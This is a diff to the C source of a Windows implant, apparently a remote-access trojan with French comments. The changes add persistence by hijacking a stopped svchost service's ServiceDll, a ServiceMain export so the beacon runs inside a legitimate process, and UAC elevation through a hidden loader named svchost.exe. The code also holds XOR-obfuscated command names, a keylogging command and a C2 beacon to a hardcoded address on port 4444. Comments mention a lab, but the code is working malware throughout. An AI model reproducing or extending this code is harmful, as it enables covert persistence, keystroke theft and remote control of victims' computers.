@@ -11,12 +11,25 @@
 #include "modules/config/config.h"
 #include "modules/fivenine/fivenine.h"
 #include "modules/injection/injection.h"
+#include <shellapi.h>
+#include <shlobj.h>
+#include <shellapi.h>
 
 #pragma comment(lib, "ws2_32.lib")
 
 #define DEFAULT_PORT 4444
 #define BEACON_INTERVAL_MS 5000
 #define RECONNECT_DELAY_MS 30000
+
+/* Handle du module DLL (renseigné par DllMain). Permet de retrouver le
+ * chemin réel de l'implant, y compris quand il est chargé par svchost.exe
+ * sous un autre compte que celui qui l'a déposé. */
+static HMODULE g_hinstDLL = NULL;
+
+void get_dll_path(char *out, size_t out_len) {
+    HMODULE h = g_hinstDLL ? g_hinstDLL : GetModuleHandleA(NULL);
+    GetModuleFileNameA(h, out, (DWORD)out_len);
+}
 
 void hide_console() {
     HWND stealth = GetConsoleWindow();
@@ -27,6 +40,53 @@ void decrypt_str(char *str, size_t len, char key) {
     for (size_t i = 0; i < len; i++) str[i] ^= key;
 }
 
+/* Délègue une opération nécessitant des droits admin au loader caché
+ * (WebCache\svchost.exe) relancé en "runas". Le compte-rendu (rc + info)
+ * est rendu via <dll_dir>\svc_status.txt écrit par le processus élevé.
+ * mode = "--svc-persist" ou "--svc-unpersist". */
+static int svc_run_elevated(const char *dll_dir, const char *mode,
+                            char *info, size_t info_len) {
+    char exe_path[MAX_PATH];
+    char status_file[MAX_PATH];
+    snprintf(exe_path, sizeof(exe_path), "%s\\svchost.exe", dll_dir);
+    snprintf(status_file, sizeof(status_file), "%s\\svc_status.txt", dll_dir);
+    DeleteFileA(status_file);
+
+    HINSTANCE h = ShellExecuteA(NULL, "runas", exe_path, mode, NULL, SW_HIDE);
+    if ((INT_PTR)h <= 32) {
+        snprintf(info, info_len, "elevation refusee ou impossible (err=%d)",
+                 (int)(INT_PTR)h);
+        return -1;
+    }
+
+    /* Attend le compte-rendu (max 30 s : le temps de valider l'UAC). */
+    for (int i = 0; i < 60; i++) {
+        Sleep(500);
+        FILE *f = fopen(status_file, "r");
+        if (f) {
+            Sleep(100); /* laisse le processus élevé finir son écriture */
+            char line[512] = {0};
+            if (fgets(line, sizeof(line), f)) {
+                int rc = -1;
+                if (sscanf(line, "%d", &rc) == 1) {
+                    char *sp = strchr(line, ' ');
+                    if (sp) {
+                        while (*sp == ' ') sp++;
+                        sp[strcspn(sp, "\r\n")] = '\0';
+                        snprintf(info, info_len, "%s", sp);
+                    }
+                }
+                fclose(f);
+                DeleteFileA(status_file);
+                return rc;
+            }
+            fclose(f);
+        }
+    }
+    snprintf(info, info_len, "elevation: pas de compte-rendu (UAC annule ?)");
+    return -1;
+}
+
 // ==========================================================
 // CODE DU PAYLOAD
 // ==========================================================
@@ -34,7 +94,19 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
     char c2_addr[64] = {0};
     int c2_port = 0;
 
-    if (config_load(c2_addr, &c2_port) != 0) {
+    /* 1. config.dat à côté de la DLL (fonctionne aussi en SYSTEM/svchost)
+     * 2. %APPDATA%\Microsoft\config.dat (dépôt utilisateur)
+     * 3. adresse codée en dur (lab) */
+    char dll_path[MAX_PATH];
+    char dll_dir[MAX_PATH];
+    get_dll_path(dll_path, sizeof(dll_path));
+    strncpy(dll_dir, dll_path, sizeof(dll_dir) - 1);
+    dll_dir[sizeof(dll_dir) - 1] = '\0';
+    char *last_slash = strrchr(dll_dir, '\\');
+    if (last_slash) *last_slash = '\0';
+
+    if (config_load_path(dll_dir, c2_addr, &c2_port) != 0 &&
+        config_load(c2_addr, &c2_port) != 0) {
         strcpy(c2_addr, "10.188.152.166");
         c2_port = DEFAULT_PORT;
     }
@@ -88,6 +160,10 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
             decrypt_str(p_unpersist, 9, 0x42);
             char p_keylog[] = {'K'^0x42, 'E'^0x42, 'Y'^0x42, 'L'^0x42, 'O'^0x42, 'G'^0x42, '\0'};
             decrypt_str(p_keylog, 6, 0x42);
+            char p_svc_persist[] = {'S'^0x42, 'V'^0x42, 'C'^0x42, '_'^0x42, 'P'^0x42, 'E'^0x42, 'R'^0x42, 'S'^0x42, 'I'^0x42, 'S'^0x42, 'T'^0x42, '\0'};
+            decrypt_str(p_svc_persist, 11, 0x42);
+            char p_svc_unpersist[] = {'S'^0x42, 'V'^0x42, 'C'^0x42, '_'^0x42, 'U'^0x42, 'N'^0x42, 'P'^0x42, 'E'^0x42, 'R'^0x42, 'S'^0x42, 'I'^0x42, 'S'^0x42, 'T'^0x42, '\0'};
+            decrypt_str(p_svc_unpersist, 13, 0x42);
 
             if (strncmp(cmd_buf, p_persist, 7) == 0) {
                 config_save(c2_addr, c2_port);
@@ -97,6 +173,32 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
                 int rc = fivenine_uninstall();
                 config_remove();
                 snprintf(output, sizeof(output), "[fivenine] uninstall rc=%d\n", rc);
+            } else if (strncmp(cmd_buf, p_svc_persist, 11) == 0) {
+                /* Persistance par hijack d'un service existant : la DLL
+                 * devient le ServiceDll d'un service svchost arrêté. */
+                config_save(c2_addr, c2_port);
+                config_save_path(dll_dir, c2_addr, c2_port);
+                char info[512];
+                int rc;
+                if (IsUserAnAdmin()) {
+                    rc = fivenine_svc_install(dll_path, info, sizeof(info));
+                } else {
+                    /* Token filtré (UAC) : délègue à la copie élevée. */
+                    rc = svc_run_elevated(dll_dir, "--svc-persist",
+                                          info, sizeof(info));
+                }
+                snprintf(output, sizeof(output), "[fivenine] svc_install rc=%d (%s)\n", rc, info);
+            } else if (strncmp(cmd_buf, p_svc_unpersist, 13) == 0) {
+                char info[512];
+                int rc;
+                if (IsUserAnAdmin()) {
+                    rc = fivenine_svc_uninstall(info, sizeof(info));
+                } else {
+                    rc = svc_run_elevated(dll_dir, "--svc-unpersist",
+                                          info, sizeof(info));
+                }
+                config_remove();
+                snprintf(output, sizeof(output), "[fivenine] svc_uninstall rc=%d (%s)\n", rc, info);
             } else if (strncmp(cmd_buf, p_keylog, 6) == 0) {
                 char *keys = start_keylog(10);
                 snprintf(output, sizeof(output), "%s", keys ? keys : "[keylog failed]");
@@ -134,11 +236,64 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
 // ==========================================================
 #ifdef BUILD_DLL
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
+    (void)lpvReserved;
     if (fdwReason == DLL_PROCESS_ATTACH) {
+        g_hinstDLL = hinstDLL;
         DisableThreadLibraryCalls(hinstDLL);
         CreateThread(NULL, 0, payload_main, NULL, 0, NULL);
     }
     return TRUE;
+}
+
+/* ==========================================================
+ * MODE SERVICE : quand la DLL est chargée par svchost.exe en tant
+ * que ServiceDll d'un service détourné, le SCM attend un export
+ * ServiceMain. On déclare le service RUNNING et on attend l'arrêt :
+ * l'implant (thread du beacon) vit dans le processus légitime.
+ * ========================================================== */
+static SERVICE_STATUS_HANDLE g_svc_status_handle = NULL;
+static HANDLE g_svc_stop_event = NULL;
+
+void WINAPI svc_ctrl_handler(DWORD ctrl) {
+    if (ctrl == SERVICE_CONTROL_STOP || ctrl == SERVICE_CONTROL_SHUTDOWN) {
+        SERVICE_STATUS ss;
+        ZeroMemory(&ss, sizeof(ss));
+        ss.dwServiceType = SERVICE_WIN32_SHARE_PROCESS;
+        ss.dwCurrentState = SERVICE_STOPPED;
+        if (g_svc_status_handle)
+            SetServiceStatus(g_svc_status_handle, &ss);
+        if (g_svc_stop_event)
+            SetEvent(g_svc_stop_event);
+    }
+}
+
+__declspec(dllexport) void WINAPI ServiceMain(DWORD argc, LPSTR *argv) {
+    /* svchost passe le nom du service dans argv[0] ; le SCM associe les
+     * status au thread, le libellé reste anodin dans tous les cas. */
+    const char *svc_name = (argc > 0 && argv && argv[0] && argv[0][0])
+                               ? argv[0] : "fsocietySvc";
+    g_svc_status_handle = RegisterServiceCtrlHandlerA(svc_name,
+                                                      svc_ctrl_handler);
+    g_svc_stop_event = CreateEventA(NULL, TRUE, FALSE, NULL);
+
+    SERVICE_STATUS ss;
+    ZeroMemory(&ss, sizeof(ss));
+    ss.dwServiceType = SERVICE_WIN32_SHARE_PROCESS;
+    ss.dwCurrentState = SERVICE_START_PENDING;
+    if (g_svc_status_handle)
+        SetServiceStatus(g_svc_status_handle, &ss);
+
+    ss.dwCurrentState = SERVICE_RUNNING;
+    ss.dwControlsAccepted = SERVICE_ACCEPT_STOP | SERVICE_ACCEPT_SHUTDOWN;
+    if (g_svc_status_handle)
+        SetServiceStatus(g_svc_status_handle, &ss);
+
+    if (g_svc_stop_event)
+        WaitForSingleObject(g_svc_stop_event, INFINITE);
+
+    ss.dwCurrentState = SERVICE_STOPPED;
+    if (g_svc_status_handle)
+        SetServiceStatus(g_svc_status_handle, &ss);
 }
 #else
 int main(int argc, char **argv) {
@@ -156,6 +311,35 @@ int main(int argc, char **argv) {
 
     char current_exe[MAX_PATH];
     GetModuleFileNameA(NULL, current_exe, MAX_PATH);
+
+    // ========================================================
+    // MODE ELEVATION : l'implant (token filtré) relance la copie cachée
+    // en runas pour exécuter l'opération admin (SVC_PERSIST / SVC_UNPERSIST).
+    // Le compte-rendu est écrit dans <WebCache>\svc_status.txt.
+    // ========================================================
+    if (argc > 1 && (strcmp(argv[1], "--svc-persist") == 0 ||
+                     strcmp(argv[1], "--svc-unpersist") == 0)) {
+        char info[512] = {0};
+        int rc = (strcmp(argv[1], "--svc-persist") == 0)
+                     ? fivenine_svc_install(hidden_dll, info, sizeof(info))
+                     : fivenine_svc_uninstall(info, sizeof(info));
+
+        char status_file[MAX_PATH];
+        strncpy(status_file, hidden_exe, sizeof(status_file) - 1);
+        status_file[sizeof(status_file) - 1] = '\0';
+        char *sl = strrchr(status_file, '\\');
+        if (sl) *sl = '\0';
+        snprintf(status_file + strlen(status_file),
+                 sizeof(status_file) - strlen(status_file),
+                 "\\svc_status.txt");
+
+        FILE *f = fopen(status_file, "w");
+        if (f) {
+            fprintf(f, "%d %s\n", rc, info);
+            fclose(f);
+        }
+        return (rc == 0) ? 0 : 1;
+    }
 
     // ========================================================
     // SCENARIO B : On est la copie cachée (Lancée par le planificateur)
